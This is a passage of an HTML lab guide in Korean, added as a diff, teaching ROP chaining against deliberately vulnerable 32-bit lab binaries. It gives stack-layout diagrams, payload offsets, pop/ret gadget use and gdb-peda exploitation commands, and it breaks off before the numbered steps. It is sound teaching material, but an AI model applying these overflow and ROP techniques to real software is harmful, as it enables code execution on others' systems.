@@ -1,0 +1,1232 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>ROP 체이닝 실습 설명서</title>
+<style>
+:root{
+  --paper:#f3f1ea; --grid:#d9dde6; --ink:#16284a; --ink2:#4a5a78; --line:#2a4274;
+  --panel:#fbfaf6; --ok:#1d6b45; --okbg:#e3f1e8; --ng:#a8401c; --ngbg:#f8e9df;
+  --hl:#fff3b8; --cmd:#101a2e; --cmdink:#e6edf7; --done:#c9d6ea;
+  --mono:Consolas,"D2Coding","Cascadia Mono",monospace;
+  --sans:"Malgun Gothic","Apple SD Gothic Neo","Noto Sans KR",sans-serif;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;font-family:var(--sans);color:var(--ink);font-size:15px;line-height:1.6;
+  background-color:var(--paper);
+  background-image:linear-gradient(var(--grid) 1px,transparent 1px),linear-gradient(90deg,var(--grid) 1px,transparent 1px);
+  background-size:24px 24px;}
+.sheet{max-width:1500px;margin:0 auto;padding:24px 20px 80px}
+code,kbd,.mono{font-family:var(--mono)}
+kbd{display:inline-block;border:1.5px solid var(--line);border-bottom-width:3px;border-radius:5px;background:#fff;
+  padding:0 7px;font-size:13px;font-weight:700;line-height:1.5;white-space:nowrap}
+code{background:#e8ebf2;border-radius:3px;padding:1px 5px;font-size:13.5px}
+a{color:var(--line)}
+h2{font-size:21px;margin:0}
+h3{font-size:16px;margin:0 0 8px}
+.small{font-size:13px;color:var(--ink2)}
+
+/* 표제란 */
+.titleblock{display:grid;grid-template-columns:1fr auto;border:2.5px solid var(--ink);background:var(--panel)}
+.titleblock .name{padding:16px 20px;border-right:2.5px solid var(--ink)}
+.titleblock h1{margin:0 0 4px;font-size:27px;letter-spacing:-.5px}
+.titleblock table{border-collapse:collapse;font-size:12.5px;height:100%}
+.titleblock td{border-bottom:1px solid var(--ink);padding:4px 12px;white-space:nowrap}
+.titleblock tr:last-child td{border-bottom:0}
+.titleblock td:first-child{border-right:1px solid var(--ink);color:var(--ink2)}
+
+.panel{background:var(--panel);border:2px solid var(--ink);margin-top:22px}
+.panel>header{display:flex;align-items:center;gap:12px;flex-wrap:wrap;border-bottom:2px solid var(--ink);padding:10px 16px;background:#e9edf5}
+.panel>.body{padding:16px}
+.tag{font-family:var(--mono);font-size:12px;font-weight:700;border:1.5px solid var(--ink);padding:1px 8px;background:#fff;white-space:nowrap}
+
+/* 전체 공정도 */
+.master{display:flex;flex-wrap:wrap;align-items:stretch;gap:0;row-gap:14px}
+.master a{flex:1 1 72px;min-width:72px;max-width:132px;text-decoration:none;color:var(--ink);border:2px solid var(--ink);background:#fff;
+  padding:8px 4px 6px;text-align:center;position:relative;margin-right:16px;font-size:12.5px;line-height:1.35}
+.master a b{display:block;font-family:var(--mono);font-size:12px;color:var(--ink2)}
+.master a .cnt{display:block;font-family:var(--mono);font-size:11.5px;margin-top:4px;color:var(--ink2)}
+.master a::after{content:"";position:absolute;right:-16px;top:50%;width:14px;height:2px;background:var(--ink)}
+.master a::before{content:"";position:absolute;right:-17px;top:50%;margin-top:-5px;border:6px solid transparent;border-left-color:var(--ink);border-right:0;z-index:1}
+.master a:last-child{margin-right:0}
+.master a:last-child::after,.master a:last-child::before{display:none}
+.master a.term{border-radius:30px;flex:0 0 58px;min-width:58px;display:flex;align-items:center;justify-content:center;font-weight:700}
+.master a.done{background:var(--done)}
+.master a.done .cnt{color:var(--ok);font-weight:700}
+.master a:hover{background:var(--hl)}
+
+/* 배치: 본문 + 오른쪽 고정 기록표 */
+.layout{display:grid;grid-template-columns:minmax(0,1fr) 250px;gap:20px;align-items:start}
+.maincol{min-width:0}
+.side{position:sticky;top:12px;max-height:calc(100vh - 24px);overflow:auto;background:var(--panel);border:2px solid var(--ink)}
+.sidehd{display:flex;align-items:center;gap:8px;padding:8px 10px;border-bottom:2px solid var(--ink);background:#e9edf5}
+.side .rec{grid-template-columns:1fr;gap:5px;padding:8px}
+.side .rec label{padding:4px 8px 5px}
+.side .rec label .top{display:flex;align-items:baseline;justify-content:space-between;gap:6px}
+.side .rec input{font-size:15px;padding:2px 7px;margin-top:2px}
+.side .rec .calc{min-height:0;margin-top:2px}
+.side .rec label.need{outline:3px solid var(--ng)}
+.sidenote{padding:0 10px 10px;font-size:12px}
+/* 기록표 */
+.rec{display:grid;grid-template-columns:repeat(auto-fit,minmax(200px,1fr));gap:12px}
+.rec .grp{font-family:var(--mono);font-size:12px;font-weight:700;color:#fff;background:var(--ink);padding:2px 8px}
+.rec label{display:block;border:1.5px solid var(--ink);background:#fff;padding:6px 10px;font-size:12.5px}
+.rec label b{font-size:13.5px}
+.rec input{width:100%;margin-top:4px;font-family:var(--mono);font-size:17px;font-weight:700;padding:5px 8px;border:1.5px solid var(--line);
+  background:var(--hl);color:var(--ink)}
+.rec input::placeholder{color:#b9b08a;font-weight:400}
+.rec .from{color:var(--ink2);font-family:var(--mono);font-size:11.5px}
+.rec .calc{font-family:var(--mono);font-size:11.5px;color:var(--ok);min-height:17px;margin-top:3px;word-break:break-all}
+
+/* 범례 */
+.legend{display:flex;flex-wrap:wrap;gap:8px 18px;font-size:13px;align-items:center}
+.legend span{display:inline-flex;align-items:center;gap:6px}
+.where{font-family:var(--mono);font-size:11.5px;font-weight:700;padding:1px 8px;border-radius:3px;color:#fff;white-space:nowrap}
+.w-cmd{background:#20304f}.w-dbg{background:#7a2e62}.w-win{background:#2c6a78}.w-you{background:#6b5a1e}
+
+/* 절차 흐름도 */
+.flow{display:grid;grid-template-columns:minmax(0,1fr) 34px minmax(0,340px);column-gap:0}
+.step{grid-column:1;border:2px solid var(--ink);background:#fff;position:relative}
+.step.done{background:#eef2f8}
+.step .hd{display:flex;align-items:center;gap:10px;padding:7px 12px;border-bottom:1.5px solid var(--ink);background:#f1f3f8}
+.step.done .hd{background:var(--done)}
+.step .no{font-family:var(--mono);font-weight:700;font-size:15px}
+.step .ttl{font-weight:700;flex:1}
+.step .chk{display:flex;align-items:center;gap:6px;font-size:12.5px;cursor:pointer;user-select:none;white-space:nowrap}
+.step .chk input{width:18px;height:18px;accent-color:var(--ok);cursor:pointer}
+.step .bd{padding:10px 12px 12px}
+.step .do{margin:0 0 4px}
+.step ol{margin:4px 0 4px;padding-left:22px}
+.cmd{display:flex;align-items:stretch;margin:8px 0;border:1.5px solid var(--cmd)}
+.cmd pre{flex:1;margin:0;background:var(--cmd);color:var(--cmdink);font-family:var(--mono);font-size:14.5px;padding:8px 12px;white-space:pre-wrap;word-break:break-all}
+.cmd pre::before{content:attr(data-p);color:#7f93b8}
+.cmd button{border:0;border-left:1.5px solid var(--cmd);background:#dfe5f0;color:var(--ink);font-family:var(--sans);font-size:12.5px;font-weight:700;padding:0 12px;cursor:pointer;white-space:nowrap}
+.cmd button:hover{background:var(--hl)}
+.ph{background:#7a2e2e;color:#ffe9c9;padding:0 4px;border-radius:2px}
+.val{background:#35507f;color:#fff3b8;padding:0 3px;border-radius:2px}
+.see{margin-top:8px;border-left:5px solid var(--ok);background:var(--okbg);padding:7px 10px}
+.see b.l{color:var(--ok);font-size:12.5px;display:block}
+.see pre,.out{margin:5px 0 0;font-family:var(--mono);font-size:13px;white-space:pre-wrap;word-break:break-all;background:#fff;border:1px solid #b9d3c3;padding:6px 8px;color:#12301f}
+details.src{margin:8px 0;border:1.5px solid #8793ad;background:#f6f7fb}
+details.src>summary{cursor:pointer;padding:5px 10px;font-size:13px;font-weight:700;list-style:none;display:flex;align-items:center;gap:8px;user-select:none}
+details.src>summary::-webkit-details-marker{display:none}
+details.src>summary::before{content:"+";font-family:var(--mono);font-size:14px;width:18px;height:18px;line-height:16px;text-align:center;border:1.5px solid var(--ink);background:#fff;flex:none}
+details.src[open]>summary::before{content:"-"}
+details.src>summary:hover{background:var(--hl)}
+details.src>summary .fn{font-family:var(--mono);font-weight:400;color:var(--ink2);font-size:12.5px}
+details.src pre{margin:0;border-top:1.5px solid #8793ad;background:#1b2338;color:#dfe6f3;font-family:var(--mono);font-size:13px;line-height:1.5;padding:10px 12px;overflow-x:auto;white-space:pre;tab-size:4}
+details.src pre .cm{color:#8fb996}
+details.src.cmdx pre{white-space:pre-wrap;word-break:break-all}
+details.src .pts{margin:0;padding:2px 12px 8px 30px;font-size:13px}
+details.src .ptshd{padding:7px 12px 0;font-size:12px;font-weight:700;color:var(--ink2)}
+table.parts{border-collapse:collapse;width:100%;font-size:13px;background:#fff}
+table.parts th{background:#e9edf5;font-size:12px;text-align:left;padding:4px 10px;border-bottom:1.5px solid #8793ad}
+table.parts td{padding:4px 10px;border-bottom:1px solid #d5dae6;vertical-align:top}
+table.parts td:first-child{font-family:var(--mono);font-size:12.5px;width:42%;color:#0f2a5c;word-break:break-word}
+details.src .pts li{margin:2px 0}
+details.src .cut{padding:4px 12px;font-size:12px;color:var(--ink2);border-top:1px dashed #8793ad}
+.say{position:relative;width:fit-content;max-width:680px;margin:12px 0 8px 10px;padding:8px 13px;background:#eef1f7;border:1.5px solid #c2cbdc;border-radius:13px;color:#56657f;font-size:13.5px;line-height:1.6}
+.say::before{content:"";position:absolute;left:20px;top:-7.5px;width:12px;height:12px;background:#eef1f7;border-left:1.5px solid #c2cbdc;border-top:1.5px solid #c2cbdc;transform:rotate(45deg)}
+.say code{color:inherit;background:#e1e6f0}
+.step.done .say{background:#f6f8fb}.step.done .say::before{background:#f6f8fb}
+.why{margin-top:8px;font-size:13px;color:var(--ink2);border-top:1px dashed #aab3c6;padding-top:6px}
+.why b{color:var(--ink)}
+
+.arrow{grid-column:1;height:26px;position:relative}
+.arrow::before{content:"";position:absolute;left:44px;top:0;bottom:6px;width:2px;background:var(--ink)}
+.arrow::after{content:"";position:absolute;left:38px;bottom:0;border:7px solid transparent;border-top-color:var(--ink);border-bottom:0}
+.arrow span{position:absolute;left:58px;top:3px;font-family:var(--mono);font-size:12px;font-weight:700;color:var(--ok)}
+
+.dec{grid-column:1;display:flex;align-items:center}
+.dec .dia{background:var(--ink);color:#fff;font-weight:700;font-size:13.5px;padding:9px 34px;min-width:92px;text-align:center;
+  clip-path:polygon(18px 0,calc(100% - 18px) 0,100% 50%,calc(100% - 18px) 100%,18px 100%,0 50%)}
+.dec .q{margin-left:10px;font-size:13.5px;font-weight:700}
+.decline{grid-column:2;align-self:center;height:2px;background:var(--ng);position:relative}
+.decline::after{content:"";position:absolute;right:-1px;top:-6px;border:7px solid transparent;border-left-color:var(--ng);border-right:0}
+.decline span{position:absolute;left:3px;top:-19px;font-family:var(--mono);font-size:11.5px;font-weight:700;color:var(--ng)}
+.fix{grid-column:3;align-self:center;border:2px dashed var(--ng);background:var(--ngbg);padding:8px 10px;font-size:13px}
+.fix b.l{color:var(--ng);display:block;font-size:12.5px}
+.fix ul{margin:3px 0 0;padding-left:18px}
+.endcap{grid-column:1;justify-self:start;margin-left:6px;border:2px solid var(--ok);color:var(--ok);background:var(--okbg);border-radius:30px;padding:5px 20px;font-weight:700}
+
+/* 도해 */
+.figs{display:grid;grid-template-columns:repeat(auto-fit,minmax(470px,1fr));gap:16px}
+.fig{border:1.5px solid var(--ink);background:#fff;padding:12px;min-width:0}
+.fig.wide{grid-column:1/-1}
+.fig .cap{font-family:var(--mono);font-size:12px;font-weight:700;color:var(--ink2);margin-bottom:8px}
+.stack{border-collapse:collapse;width:100%;font-family:var(--mono);font-size:12.5px}
+.stack td{border:1.5px solid var(--ink);padding:5px 8px}
+.stack td.off{border:0;text-align:right;color:var(--ink2);white-space:nowrap;width:1%;padding-right:10px}
+.stack td.note{border:0;font-family:var(--sans);font-size:12.5px;color:var(--ink2);padding-left:10px}
+.c-buf{background:#e6ebf5}.c-n{background:#ffe2a8}.c-h{background:#ffc9b0}.c-s{background:#d5ecd9}.c-x{background:#f1f1f1;color:#666}
+.n{display:inline-block;background:var(--ink);color:#fff;border-radius:50%;width:19px;height:19px;line-height:19px;text-align:center;font-size:11.5px;font-weight:700;margin-right:4px;font-family:var(--mono)}
+/* 페이로드 상자 */
+.pay{display:flex;flex-wrap:wrap;align-items:stretch;gap:6px 0}
+.pay .pb{border:1.5px solid var(--ink);padding:5px 8px;text-align:center;font-family:var(--mono);font-size:12px;line-height:1.4;display:flex;flex-direction:column;justify-content:center;min-width:86px}
+.pay .pb .v{font-weight:700;white-space:nowrap}
+.pay .pb .s{color:var(--ink2);font-size:11.5px}
+.pay .pb .c{font-family:var(--sans);font-size:11.5px;color:var(--ink2);border-top:1px dashed #8793ad;margin-top:4px;padding-top:3px}
+.pay .plus{display:flex;align-items:center;padding:0 5px;font-family:var(--mono);font-weight:700;color:var(--ink2)}
+/* gdb 화면 */
+.gdbscr{border:2px solid var(--ink);font-size:12.5px}
+.gdbscr>div{border-bottom:1px solid var(--ink);padding:6px 8px;background:#fff}
+.gdbscr>div:last-child{border-bottom:0}
+.gdbscr .bar{background:#e9edf5;font-family:var(--mono);font-size:12px;height:auto;border-left:0;border-right:0;border-top:0;min-width:0;flex:none}
+.gdbscr pre{margin:4px 0 0;font-family:var(--mono);font-size:12px;white-space:pre-wrap;word-break:break-all;color:#12301f}
+.pipe{display:grid;grid-template-columns:minmax(0,1fr) 170px minmax(0,1fr) 190px minmax(0,1.25fr);align-items:stretch}
+.pipe .box{border:2px solid var(--ink);background:#fff;padding:10px 12px;font-size:13.5px}
+.pipe .box b.t{display:block;font-size:14.5px;margin-bottom:2px}
+.pipe .box .mono{font-size:12.5px;color:var(--ink2)}
+.pipe .via{position:relative;display:flex;flex-direction:column;justify-content:center;align-items:center;text-align:center;font-family:var(--mono);font-size:12px;font-weight:700;padding:4px 6px 26px;line-height:1.35}
+.pipe .via::before{content:"";position:absolute;left:0;right:8px;bottom:14px;height:2px;background:var(--ink)}
+.pipe .via::after{content:"";position:absolute;right:0;bottom:8px;border:7px solid transparent;border-left-color:var(--ink);border-right:0}
+.pipe .via small{font-family:var(--sans);font-weight:400;color:var(--ink2);font-size:11.5px}
+.users{display:grid;grid-template-columns:repeat(auto-fit,minmax(250px,1fr));gap:12px;margin-top:14px}
+.users div{border:1.5px solid var(--ink);background:#fff;padding:8px 12px;font-size:13.5px}
+.users b.t{display:block}
+table.map{border-collapse:collapse;width:100%;font-size:13px;margin-top:14px}
+table.map th,table.map td{border:1.5px solid var(--ink);padding:5px 9px;text-align:left;vertical-align:top}
+table.map th{background:#e9edf5;font-size:12.5px}
+table.map td.m{font-family:var(--mono);white-space:nowrap}
+@media (max-width:1140px){.pipe{grid-template-columns:1fr}.pipe .via{padding:6px 0 6px}.pipe .via::before,.pipe .via::after{display:none}.pipe .via b::after{content:" ↓"}}
+table.keys{border-collapse:collapse;width:100%;font-size:13.5px}
+table.keys td,table.keys th{border:1px solid #9aa6bd;padding:5px 9px;text-align:left;vertical-align:top}
+table.keys th{background:#e9edf5}
+table.keys td.mono{font-size:13px}
+.btn{border:1.5px solid var(--ink);background:#fff;color:var(--ink);font-family:var(--sans);font-size:12.5px;font-weight:700;padding:3px 12px;cursor:pointer}
+.btn:hover{background:var(--hl)}
+.bar{flex:1;min-width:120px;height:10px;border:1.5px solid var(--ink);background:#fff}
+.bar i{display:block;height:100%;background:var(--ok);width:0}
+.note{border-left:5px solid var(--line);background:#e9edf5;padding:8px 12px;margin-top:12px;font-size:13.5px}
+h3.sub{margin:18px 0 6px}
+ul.refs{margin:4px 0 0;padding-left:20px;font-size:13.5px}
+
+@media (max-width:1040px){
+  .layout{grid-template-columns:minmax(0,1fr)}
+  .side{order:-1;top:0;z-index:5;max-height:none;box-shadow:0 3px 8px rgba(22,40,74,.25)}
+  .sidehd,.sidenote,.side .from,.side .grp{display:none}
+  .side .rec{grid-template-columns:repeat(5,minmax(0,1fr));gap:6px;padding:6px}
+  .side .rec label{padding:4px 6px}
+  .side .rec label b{font-size:12px}
+  .side .rec label .top{display:block}
+  .side .rec input{font-size:13px;margin-top:2px}
+  .side .calc{display:none}
+}
+@media (max-width:1140px){
+  .flow{grid-template-columns:minmax(0,1fr)}
+  .decline{display:none}
+  .fix{grid-column:1;margin:8px 0 0 26px}
+  .titleblock{grid-template-columns:1fr}
+  .titleblock .name{border-right:0;border-bottom:2.5px solid var(--ink)}
+  .figs{grid-template-columns:minmax(0,1fr)}
+}
+@media print{
+  body{background:#fff}
+  .cmd button,.btn,.chk{display:none!important}
+  .side{position:static;max-height:none}
+  .panel,.step,.dec,.fix{break-inside:avoid}
+}
+</style>
+</head>
+<body>
+<div class="sheet">
+<div class="layout">
+<div class="maincol">
+
+<div class="titleblock">
+  <div class="name">
+    <h1>ROP 체이닝(Return Oriented Programming) 실습 설명서</h1>
+    <div>위에서 아래로, 상자 하나씩. <b>할 일</b>을 하고 → <b>보여야 하는 것</b>과 비교하고 → 맞으면 체크하고 다음 상자로 간다.</div>
+  </div>
+  <table>
+    <tr><td>대상</td><td class="mono">rop1a · rop1b (x86 32비트 리눅스)</td></tr>
+    <tr><td>도구</td><td class="mono">gcc -m32 · gdb-peda · Python 2</td></tr>
+    <tr><td>목표</td><td>rop1 → rop2 → rop3 → exit 가 차례로 실행된다</td></tr>
+    <tr><td>환경</td><td class="mono">Windows + Docker Desktop · 실습 이미지 rop-lab</td></tr>
+    <tr><td>검증</td><td class="mono">2026-12-27 전 명령 실행 확인</td></tr>
+  </table>
+</div>
+
+<!-- 전체 공정도 -->
+<section class="panel">
+  <header><span class="tag">도면 A</span><h2>전체 공정도</h2>
+    <div class="bar"><i id="totalbar"></i></div><span class="mono small" id="totaltxt"></span>
+    <button class="btn" id="resetbtn">체크·기록 초기화</button></header>
+  <div class="body">
+    <div class="master" id="master"></div>
+    <div class="note"><b>값이 예시와 다를 때:</b> 초록 상자의 주소는 검증 환경에서 나온 예시다. <code>rop1</code> · <code>rop2</code> · <code>rop3</code> 과 가젯의 주소는 같은 실습 이미지에서 컴파일하므로 어느 PC 에서나 같다. <code>exit</code> 주소와 스택 주소(<code>0xffff…</code>)는 PC 에 따라 다를 수 있다. 다르면 내 화면의 값을 기록표에 적으면 된다. 명령어에는 기록표의 값이 들어간다.</div>
+  </div>
+</section>
+
+<!-- 원리 도해 -->
+<section class="panel" id="figs">
+  <header><span class="tag">도면 B</span><h2>원리 도해 (실습 중에 옆에 띄워두고 본다)</h2></header>
+  <div class="body">
+    <div class="figs">
+      <div class="fig">
+        <div class="cap">B-1. 1차 체인: vulnerable() 이 ret 하기 직전의 스택</div>
+        <table class="stack">
+          <tr><td class="off">높은 주소 · +124</td><td class="c-s"><b>&amp;exit()</b></td><td class="note"><span class="n">4</span>rop3() 의 <code>ret</code> 이 꺼낸다</td></tr>
+          <tr><td class="off">+120</td><td class="c-s"><b>&amp;rop3()</b></td><td class="note"><span class="n">3</span>rop2() 의 <code>ret</code> 이 꺼낸다</td></tr>
+          <tr><td class="off">+116</td><td class="c-s"><b>&amp;rop2()</b></td><td class="note"><span class="n">2</span>rop1() 의 <code>ret</code> 이 꺼낸다</td></tr>
+          <tr><td class="off"><b>+112</b></td><td class="c-s"><b>&amp;rop1()</b></td><td class="note"><span class="n">1</span>vulnerable() 의 <code>ret</code> 이 꺼낸다. 원래는 main 으로 돌아가는 주소</td></tr>
+          <tr><td class="off"><b>+108</b></td><td class="c-h">BBBB</td><td class="note">저장된 EBP 자리. 00 이 아닌 4바이트면 된다</td></tr>
+          <tr><td class="off">낮은 주소 · +0</td><td class="c-buf">AAAA… (A 108개)</td><td class="note">넘치게 채운 <code>buffer[100]</code> 과 그 위 8바이트</td></tr>
+        </table>
+        <div class="small" style="margin-top:8px"><code>strcpy</code> 는 낮은 주소에서 높은 주소로 쓴다(넘치는 방향 ↑). <code>ret</code> 은 낮은 쪽부터 하나씩 꺼낸다(①→④). 왼쪽 숫자는 버퍼 시작에서의 거리이고, +112 는 공정 2에서 직접 구한다.</div>
+      </div>
+      <div class="fig">
+        <div class="cap">B-2. 2차 체인: 인자와 가젯이 끼어든 스택</div>
+        <table class="stack">
+          <tr><td class="off">높은 주소 · +144</td><td class="c-s"><b>&amp;exit()</b></td><td class="note"><span class="n">6</span>pop pop ret 가젯의 <code>ret</code> 이 꺼낸다</td></tr>
+          <tr><td class="off">+140</td><td class="c-n">rop3 arg2 (0xc0d3c0d3)</td><td class="note">가젯의 둘째 <code>pop</code> 이 버린다</td></tr>
+          <tr><td class="off">+136</td><td class="c-n">rop3 arg1 (0xdeaddead)</td><td class="note">가젯의 첫째 <code>pop</code> 이 버린다</td></tr>
+          <tr><td class="off">+132</td><td class="c-h"><b>pop; pop; ret</b></td><td class="note"><span class="n">5</span>rop3() 의 복귀 주소. 인자 2개를 치우고 exit 로</td></tr>
+          <tr><td class="off">+128</td><td class="c-s"><b>&amp;rop3()</b></td><td class="note"><span class="n">4</span>pop ret 가젯의 <code>ret</code> 이 꺼낸다</td></tr>
+          <tr><td class="off">+124</td><td class="c-n">rop2 arg1 (0xbeefbeef)</td><td class="note">가젯의 <code>pop</code> 이 버린다</td></tr>
+          <tr><td class="off">+120</td><td class="c-h"><b>pop; ret</b></td><td class="note"><span class="n">3</span>rop2() 의 복귀 주소. 인자 1개를 치우고 rop3 로</td></tr>
+          <tr><td class="off">+116</td><td class="c-s"><b>&amp;rop2(int a)</b></td><td class="note"><span class="n">2</span>rop1() 의 <code>ret</code> 이 꺼낸다</td></tr>
+          <tr><td class="off"><b>+112</b></td><td class="c-s"><b>&amp;rop1()</b></td><td class="note"><span class="n">1</span>vulnerable() 의 <code>ret</code> 이 꺼낸다</td></tr>
+          <tr><td class="off"><b>+108</b></td><td class="c-h">BBBB</td><td class="note">저장된 EBP 자리</td></tr>
+          <tr><td class="off">낮은 주소 · +0</td><td class="c-buf">AAAA… (A 108개)</td><td class="note">넘치게 채운 <code>buffer[100]</code></td></tr>
+        </table>
+        <div class="small" style="margin-top:8px">규칙은 하나다: <b>함수 주소 · 그 함수가 돌아갈 주소 · 그 함수의 인자</b> 순서. 인자가 있는 함수는 돌아갈 주소 자리에 인자 개수만큼 <code>pop</code> 하는 가젯을 적는다.</div>
+      </div>
+      <div class="fig wide">
+        <div class="cap">B-3. 1차 페이로드 (기록표 값이 들어간다)</div>
+        <div class="pay" id="pay1"></div>
+        <div class="small" style="margin-top:8px">왼쪽이 낮은 주소(먼저 쓰이는 쪽)다. 앞의 두 상자가 112바이트. 주소는 낮은 바이트부터 적는다: <code>0x565561a9</code> → <code>\xa9\x61\x55\x56</code>.</div>
+      </div>
+      <div class="fig wide">
+        <div class="cap">B-4. 2차 페이로드 (기록표 값이 들어간다)</div>
+        <div class="pay" id="pay2"></div>
+        <div class="small" style="margin-top:8px">노란 상자는 주소가 아니라 인자 값이다. 스택에 4바이트로 놓이는 것은 같아서 똑같이 뒤집어 적는다.</div>
+      </div>
+      <div class="fig">
+        <div class="cap">B-5. ret 과 pop 이 하는 일</div>
+        <table class="keys">
+          <tr><th>명령</th><th>하는 일</th><th>ESP</th></tr>
+          <tr><td class="mono">ret</td><td>스택 맨 위 4바이트를 꺼내 <b>EIP</b> 에 넣는다 = 그 주소로 점프</td><td class="mono">+4</td></tr>
+          <tr><td class="mono">pop 레지스터</td><td>스택 맨 위 4바이트를 꺼내 <b>레지스터</b>에 넣는다 = 값을 버리는 데 쓴다</td><td class="mono">+4</td></tr>
+          <tr><td class="mono">leave</td><td>ESP 를 EBP 로 되돌리고, 저장해 둔 EBP 를 꺼낸다. <code>ret</code> 바로 앞에 온다</td><td class="mono">-</td></tr>
+        </table>
+        <div class="small" style="margin-top:8px"><code>ret</code> 은 꺼낸 값이 정말 돌아갈 주소인지 검사하지 않는다. 그래서 스택에 주소를 줄지어 적어 두면 <code>ret</code> 을 만날 때마다 다음 주소로 넘어간다. 이것이 체인이다.</div>
+      </div>
+      <div class="fig">
+        <div class="cap">B-6. gdb-peda 화면에서 볼 곳</div>
+        <div class="gdbscr">
+          <div class="bar">[----registers----]</div>
+          <div><span class="n">1</span><b>registers</b> · <code>EIP</code> = 다음에 실행할 명령의 주소, <code>ESP</code> = 스택 맨 위의 주소, <code>EBP</code></div>
+          <div class="bar">[----code----]</div>
+          <div><span class="n">2</span><b>code</b> · <code>=&gt;</code> 가 붙은 줄이 다음에 실행될 명령이다</div>
+          <div class="bar">[----stack----]</div>
+          <div><span class="n">3</span><b>stack</b> · <code>0000|</code> 줄 = 스택 맨 위([esp]). <code>ret</code> 이 꺼낼 값이다. <code>0004|</code> = [esp+4], <code>0008|</code> = [esp+8]</div>
+          <div class="bar"><span class="n">4</span>마지막 줄: <b>Breakpoint 1, 0x56556254 in vulnerable ()</b> 처럼 멈춘 이유와 위치</div>
+        </div>
+        <div class="small" style="margin-top:8px">프로그램이 멈출 때마다 이 세 칸이 다시 그려진다. 값 뒤의 <code>--&gt;</code> 는 “그 주소에 들어 있는 것”이고, <code>(&lt;rop1&gt;: push ebp)</code> 는 그 주소가 어느 함수의 어떤 명령인지 알려 준다.</div>
+      </div>
+      <div class="fig wide">
+        <div class="cap">B-7. 쓰는 gdb 명령은 이것뿐</div>
+        <table class="keys">
+          <tr><th>명령</th><th>하는 일</th><th>쓰는 공정</th></tr>
+          <tr><td class="mono">b main &nbsp;/&nbsp; b *rop3+48</td><td>중단점. 함수 시작, 또는 “함수 시작에서 48바이트 뒤의 명령”에 건다</td><td>1, 4, 5, 7</td></tr>
+          <tr><td class="mono">r &nbsp;/&nbsp; r 인자</td><td>프로그램을 처음부터 실행한다. 뒤에 적은 것이 프로그램의 인자가 된다</td><td>1, 2, 4, 5, 7</td></tr>
+          <tr><td class="mono">c</td><td>다음 중단점(또는 종료)까지 계속 실행한다. 실행 중일 때만 쓸 수 있다</td><td>4, 7</td></tr>
+          <tr><td class="mono">si</td><td>명령 한 줄만 실행한다</td><td>7</td></tr>
+          <tr><td class="mono">p rop1</td><td>이름으로 주소를 출력한다</td><td>1, 5</td></tr>
+          <tr><td class="mono">x/32x 주소 &nbsp;/&nbsp; x/2i 주소</td><td>메모리를 본다. 4바이트 16진수 32개 / 명령 2줄</td><td>4, 5</td></tr>
+          <tr><td class="mono">pattern create 200 &nbsp;/&nbsp; pattern offset 값</td><td>(peda) 겹치지 않는 패턴을 만들고 / 값이 패턴의 몇 번째인지 찾는다</td><td>2</td></tr>
+          <tr><td class="mono">ropgadget</td><td>(peda) 프로그램 안의 가젯 주소를 찾는다</td><td>5</td></tr>
+          <tr><td class="mono">q</td><td>gdb 를 끝낸다. 프로그램이 살아 있으면 <code>y</code> 로 확인한다</td><td>전체</td></tr>
+        </table>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section class="panel" id="figc">
+  <header><span class="tag">도면 C</span><h2>페이로드가 프로그램 안에서 가는 길</h2></header>
+  <div class="body">
+    <div class="pipe">
+      <div class="box"><b class="t">① 셸의 명령줄</b><code>"$(python -c 'print …')"</code><br><span class="mono">Python 2 가 출력한 바이트열이 인자 한 개가 된다</span></div>
+      <div class="via"><b>vulnerable(argv[1])</b><small>main 이 인자의 주소를<br>그대로 넘긴다</small></div>
+      <div class="box"><b class="t">② 인자 문자열</b>스택의 높은 곳에 놓인 원본<br><span class="mono">00 바이트에서 끝나는 문자열</span></div>
+      <div class="via"><b>strcpy(buffer, string)</b><small>00 을 만날 때까지<br>buffer 부터 차례로 복사</small></div>
+      <div class="box"><b class="t">③ vulnerable() 의 스택</b>인자의 <b>n</b>번째 바이트 → 주소 <b>buffer + n</b><br><span class="mono">길이 검사도, 변환도 없다</span></div>
+    </div>
+
+    <div class="note" style="margin-top:14px">프로그램이 하는 일은 여기까지다. <code>buffer</code> 의 내용을 해석하는 코드는 없다. 그런데도 페이로드가 “쓰이는” 이유는, buffer 를 넘쳐 흐른 바이트가 <b>다른 것이 읽는 칸</b>에 들어가 있기 때문이다.</div>
+
+    <div class="users">
+      <div><b class="t">읽는 쪽 1 — strcpy</b>인자를 스택에 복사할 뿐이다. 100바이트 칸인지 모른다. 00 바이트에서 멈추므로 주소에 00 이 있으면 그 뒤는 들어가지 않는다.</div>
+      <div><b class="t">읽는 쪽 2 — CPU 의 ret</b>함수가 끝날 때 스택 맨 위 4바이트를 주소로 믿고 점프한다. 그 4바이트가 페이로드의 +112 부터다.</div>
+      <div><b class="t">읽는 쪽 3 — 불려 간 함수</b>rop2, rop3 는 들어선 순간의 [esp+4], [esp+8] 을 인자로 읽는다. 그 자리도 페이로드의 일부다.</div>
+    </div>
+
+    <table class="map">
+      <thead><tr><th>페이로드 안의 위치</th><th>넣는 값 (2차 체인)</th><th>원래 그 자리에 있던 것</th><th>누가 읽나</th></tr></thead>
+      <tbody id="mapbody"></tbody>
+    </table>
+    <div class="small" style="margin-top:6px">값 칸은 기록표를 채우면 내 주소로 바뀐다. 1차 체인은 +112 부터 rop1 · rop2 · rop3 · exit 네 칸만 있는 더 단순한 경우다.</div>
+
+    <div class="note"><b>직접 확인하는 곳:</b> 소스는 공정 1-1, 5-1 의 “소스 보기”, 메모리에 들어온 모습은 공정 4-3 의 <code>x/32x $esp-112</code>, 가젯이 인자를 치우는 모습은 공정 7 에서 <code>si</code> 로 한 줄씩 본다.</div>
+  </div>
+</section>
+
+<section class="panel">
+  <header><span class="tag">범례</span>
+    <div class="legend">
+      <span><span class="where w-you">탐색기</span> Windows</span>
+      <span><span class="where w-cmd">셸</span> 실습 창 <code>root@rop-lab:~/labs/rop1#</code></span>
+      <span><span class="where w-dbg">gdb</span> <code>gdb-peda$</code></span>
+      <span><span class="where w-win">python</span> <span class="where w-win">편집기</span></span>
+      <span>▮ <b style="color:var(--ok)">초록</b> = 보여야 하는 것</span>
+      <span>▯ <b style="color:var(--ng)">점선</b> = 안 맞을 때 조치</span>
+      <span><b>[+] 소스 보기</b> = 그 파일·명령이 실제로 하는 일</span>
+    </div>
